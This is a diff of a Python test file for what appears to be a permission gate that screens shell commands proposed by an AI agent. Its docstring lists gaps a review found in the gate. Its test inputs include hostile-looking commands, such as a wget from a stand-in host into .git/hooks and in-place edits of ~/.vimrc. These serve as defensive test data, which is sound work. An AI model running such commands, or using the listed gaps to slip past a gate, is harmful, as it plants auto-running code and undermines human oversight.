@@ -2,7 +2,7 @@
 """#494: what the review of PR #239 found the gate let through. GLOBIGNORE (* takes .ssh too), a Glob pattern written as file://,
 files run by themselves that were missing (.envrc, .vimrc, .husky …), writing commands it did not read as writing (awk -i inplace,
 sponge, tar x -C ~, wget -P, git clone, patch), and a long unclosed [ that took seconds. Read with a made-up HOME, never run."""
-import os, sys, tempfile, time, unittest
+import os, sys, tempfile, time, unittest, unittest.mock
 from pathlib import Path
 
 FAKE = tempfile.mkdtemp(prefix='zook-494-home-')
@@ -76,6 +76,29 @@ class GateLow494(unittest.TestCase):
         self.assertIn('system', kinds('git clone /opt/repos/demo.git ~/.config/fish'))
         self.assertEqual(kinds("awk '/inplace/ {print}' ~/.vimrc"), [])  # 5: only the inplace extension writes
         for line in ('awk -i inplace 1 ~/.vimrc', 'awk -iinplace 1 ~/.vimrc', 'gawk --include inplace 1 ~/.vimrc', 'awk -i inplace.awk 1 ~/.vimrc'):
+            self.assertIn('system', kinds(line), line)
+
+    def test_release_review_of_23e7a2a(self):
+        data = os.path.join(FAKE, 'zook-data'); bot = os.path.join(data, 'workspaces', 'Bot'); os.makedirs(os.path.join(bot, 'proj'), exist_ok=True)
+        was = os.environ.get('ZOOK_DATA_DIR'); os.environ['ZOOK_DATA_DIR'] = data
+        try:
+            with unittest.mock.patch.object(gate, 'ask', return_value=True):  # 1: a card stays a card, never 「檔案在檢查時變動了」
+                for line in ('cd $D && wget https://x.example/a.pdf', 'cd "$(mktemp -d)" && wget https://x.example/a.tgz && tar xzf a.tgz', 'cd $PROJ && wget https://x.example/a.pdf'):
+                    self.assertEqual(gate.decide('Bash', {'command': line}, bot), (True, ''), line)
+            for line in ('patch -p1 < d.diff', 'patch --version', 'wget -P . https://x.example/a.pdf', 'cd proj && patch -p1 < ../d.diff'):  # 2: a Bot's own work
+                self.assertEqual([k for k, _ in gate.boundaries('Bash', {'command': line}, bot)], [], line)
+        finally:
+            if was is None: os.environ.pop('ZOOK_DATA_DIR', None)
+            else: os.environ['ZOOK_DATA_DIR'] = was
+        os.makedirs(os.path.join(FAKE, 'proj'), exist_ok=True)
+        for line in ('cd proj && tar xf a.tar', 'cd proj && unzip a.zip'):  # 3: unpacked in proj, not in the home folder it started in
+            self.assertEqual([k for k, _ in gate.boundaries('Bash', {'command': line}, FAKE)], [], line)
+        found = gate.boundaries('Bash', {'command': 'wget -P .git/hooks http://x.example/.zshrc'}, self.work)  # 4: each place once, fits a card
+        self.assertEqual([k for k, _ in found], ['system']); self.assertLessEqual(len(found[0][1]), gate.MAX_TITLE, found)
+        self.assertEqual(found[0][1].count('.git/hooks'), 1, found)
+        start = time.process_time(); kinds('git ' + '-C a ' * 200 + 'clone ' + 'u ' * 200)  # 5: linear
+        self.assertLess(time.process_time() - start, 2)
+        for line in ('cd ~ && wget -oOUT.log http://x.example/.zshrc', 'cd ~ && wget -UOpera http://x.example/.zshrc'):  # 6: -o's value, not -O
             self.assertIn('system', kinds(line), line)
 
     def test_long_unclosed_bracket_is_quick(self):
